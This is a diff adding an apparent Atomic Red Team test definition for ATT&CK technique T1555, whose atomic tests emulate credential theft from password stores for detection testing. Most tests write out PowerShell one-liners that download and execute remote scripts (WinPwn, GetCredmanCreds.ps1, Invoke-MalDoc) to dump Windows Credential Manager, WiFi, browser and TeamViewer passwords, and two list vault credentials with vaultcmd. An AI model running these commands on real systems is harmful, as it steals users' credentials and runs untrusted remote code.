@@ -1,0 +1,55 @@
+{
+  "ID": "T1555",
+  "Title": "Credentials from Password Stores",
+  "Description": "Adversaries search common password storage locations, such as the Windows Credential Manager vault, browser-saved logins, and third-party password managers, to obtain credentials for accounts and services.",
+  "atomic_tests": [
+    {
+      "title": "Extract Windows Credential Manager via VBA",
+      "auto_generated_guid": "234f9b7c-b53d-4f32-897b-b880a6c9ea7b",
+      "description": "Executes a malicious Word macro that extracts credentials from Windows Credential Manager and writes them to a temp file.",
+      "command": "[Net.ServicePointManager]::SecurityProtocol = [Net.SecurityProtocolType]::Tls12\nIEX (iwr \"https://raw.githubusercontent.com/redcanaryco/atomic-red-team/master/atomics/T1204.002/src/Invoke-MalDoc.ps1\" -UseBasicParsing)\nInvoke-Maldoc -macroFile \"PathToAtomicsFolder\\T1555\\src\\T1555-macrocode.txt\" -officeProduct \"Word\" -sub \"Extract\"\n"
+    },
+    {
+      "title": "Dump credentials from Windows Credential Manager With PowerShell [windows Credentials]",
+      "auto_generated_guid": "c89becbe-1758-4e7d-a0f4-97d2188a23e3",
+      "description": "Downloads and runs a PowerShell script to extract Windows Credentials vault entries from Windows Credential Manager.",
+      "command": "IEX (IWR 'https://raw.githubusercontent.com/TriggerMan-S/Windows-Credential-Manager/4ad208e70c80dd2a9961db40793da291b1981e01/GetCredmanCreds.ps1' -UseBasicParsing); Get-PasswordVaultCredentials -Force   \n"
+    },
+    {
+      "title": "Dump credentials from Windows Credential Manager With PowerShell [web Credentials]",
+      "auto_generated_guid": "8fd5a296-6772-4766-9991-ff4e92af7240",
+      "description": "Downloads and runs a PowerShell script to extract Web Credentials vault entries from Windows Credential Manager.",
+      "command": "IEX (IWR 'https://raw.githubusercontent.com/TriggerMan-S/Windows-Credential-Manager/4ad208e70c80dd2a9961db40793da291b1981e01/GetCredmanCreds.ps1' -UseBasicParsing); Get-CredManCreds -Force\n"
+    },
+    {
+      "title": "Enumerate credentials from Windows Credential Manager using vaultcmd.exe [Windows Credentials]",
+      "auto_generated_guid": "36753ded-e5c4-4eb5-bc3c-e8fba236878d",
+      "description": "Uses the built-in vaultcmd.exe utility to list credentials stored in the Windows Credentials vault.",
+      "command": "vaultcmd /listcreds:\"Windows Credentials\" /all\n"
+    },
+    {
+      "title": "Enumerate credentials from Windows Credential Manager using vaultcmd.exe [Web Credentials]",
+      "auto_generated_guid": "bc071188-459f-44d5-901a-f8f2625b2d2e",
+      "description": "Uses the built-in vaultcmd.exe utility to list credentials stored in the Web Credentials vault.",
+      "command": "vaultcmd /listcreds:\"Web Credentials\" /all\n"
+    },
+    {
+      "title": "WinPwn - Loot local Credentials - lazagne",
+      "auto_generated_guid": "079ee2e9-6f16-47ca-a635-14efcd994118",
+      "description": "Downloads and runs WinPwn's lazagnemodule function to retrieve passwords stored by common local software.",
+      "command": "iex(new-object net.webclient).downloadstring('https://raw.githubusercontent.com/S3cur3Th1sSh1t/WinPwn/121dcee26a7aca368821563cbe92b2b5638c5773/WinPwn.ps1')\nlazagnemodule -consoleoutput -noninteractive\n"
+    },
+    {
+      "title": "WinPwn - Loot local Credentials - Wifi Credentials",
+      "auto_generated_guid": "afe369c2-b42e-447f-98a3-fb1f4e2b8552",
+      "description": "Downloads and runs WinPwn's wificreds function to extract stored WiFi credentials.",
+      "command": "iex(new-object net.webclient).downloadstring('https://raw.githubusercontent.com/S3cur3Th1sSh1t/WinPwn/121dcee26a7aca368821563cbe92b2b5638c5773/WinPwn.ps1')\nwificreds -consoleoutput -noninteractive  \n"
+    },
+    {
+      "title": "WinPwn - Loot local Credentials - Decrypt Teamviewer Passwords",
+      "auto_generated_guid": "db965264-3117-4bad-b7b7-2523b7856b92",
+      "description": "Downloads and runs WinPwn's decryptteamviewer function to decrypt stored TeamViewer passwords.",
+      "command": "iex(new-object net.webclient).downloadstring('https://raw.githubusercontent.com/S3cur3Th1sSh1t/WinPwn/121dcee26a7aca368821563cbe92b2b5638c5773/WinPwn.ps1')\ndecryptteamviewer -consoleoutput -noninteractive  \n"
+    }
+  ]
+}
